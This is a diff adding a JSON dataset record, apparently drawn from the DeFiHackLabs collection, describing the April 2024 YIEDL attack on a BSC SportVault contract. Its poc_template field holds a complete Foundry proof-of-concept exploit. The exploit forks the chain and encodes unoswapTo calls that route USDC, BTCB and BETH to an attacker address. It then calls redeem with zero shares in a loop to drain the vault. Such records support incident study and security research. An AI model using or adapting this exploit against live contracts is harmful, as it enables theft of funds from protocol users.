@@ -1,0 +1,26 @@
+{
+  "id": "defihack_20240401_yiedl",
+  "slug": "yiedl_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "YIEDL",
+  "attack_date": "2024-04-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "YIEDL - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @Analysis\n// https://twitter.com/Phalcon_xyz/status/1782966566042181957\n// @TX\n// https://app.blocksec.com/explorer/tx/bsc/0x49ca5e188c538b4f2efb45552f13309cc0dd1f3592eee54decfc9da54620c2ec\n\ninterface ISportVault {\n    function redeem(\n        uint256 sharesToRedeem,\n        address receivingAsset,\n        uint256 minTokensToReceive,\n        bytes[] calldata dataList,\n        bool useDiscount\n    ) external returns (uint256 tokensToReturn);\n}\n\ncontract ContractTest is Test {\n    IERC20 USDC = IERC20(0x8AC76a51cc950d9822D68b83fE1Ad97B32Cd580d);\n    IERC20 BTCB = IERC20(0x7130d2A12B9BCbFAe4f2634d864A1Ee1Ce3Ead9c);\n    IERC20 BETH = IERC20(0x2170Ed0880ac9A755fd29B2688956BD959F933F8);\n    IERC20 BUSD = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    ISportVault sportVault = ISportVault(0x4eDda16AB4f4cc46b160aBC42763BA63885862a4);\n\n    address Attacker = address(0x1111111111111111111111111111111111111111);\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 38_126_753);\n    }\n\n    function testExploit() public {\n        bytes[] memory dataList = new bytes[](11); //@note mock data list - unoswapTo\n        uint256[] memory pools = new uint256[](1);\n        pools[0] = uint256(\n            28_948_022_309_329_048_857_350_594_136_651_893_637_891_169_795_467_361_725_136_627_244_723_734_772_827\n        );\n        dataList[0] = abi.encodeWithSignature(\n            \"unoswapTo(address,address,uint256,uint256,uint256[])\",\n            Attacker,\n            address(USDC),\n            2_331_516_232_778_274_153_239,\n            0,\n            pools\n        );\n\n        pools[0] = uint256(\n            28_948_022_309_329_048_857_350_594_135_968_575_911_172_281_388_296_638_049_447_197_314_275_709_206_658\n        );\n        dataList[1] = abi.encodeWithSignature(\n            \"unoswapTo(address,address,uint256,uint256,uint256[])\",\n            Attacker,\n            address(BTCB),\n            16_071_737_934_381_556,\n            0,\n            pools\n        );\n\n        pools[0] = uint256(\n            28_948_022_309_329_048_857_350_594_136_076_890_004_755_093_450_729_657_598_371_073_172_666_212_569_020\n        );\n        dataList[2] = abi.encodeWithSignature(\n            \"unoswapTo(address,address,uint256,uint256,uint256[])\",\n            Attacker,\n            address(BETH),\n            256_895_663_903_293_078,\n            0,\n            pools\n        );\n\n        dataList[3] = new bytes(0);\n        dataList[4] = new bytes(0);\n        dataList[5] = new bytes(0);\n        dataList[6] = new bytes(0);\n        dataList[7] = new bytes(0);\n        dataList[8] = new bytes(0);\n        dataList[9] = new bytes(0);\n        dataList[10] = new bytes(0);\n\n        console2.log(\"Attacker BNB balance before: \", Attacker.balance);\n\n        for (uint256 i = 0; i < 20; i++) {\n            USDC.balanceOf(address(sportVault));\n            BTCB.balanceOf(address(sportVault));\n            BETH.balanceOf(address(sportVault));\n            BUSD.balanceOf(address(sportVault));\n\n            sportVault.redeem(0, address(BUSD), 0, dataList, false);\n        }\n\n        console2.log(\"Attacker BNB balance after: \", Attacker.balance);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-04/YIEDL_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/Phalcon_xyz/status/1782966566042181957",
+      "https://app.blocksec.com/explorer/tx/bsc/0x49ca5e188c538b4f2efb45552f13309cc0dd1f3592eee54decfc9da54620c2ec"
+    ]
+  }
+}
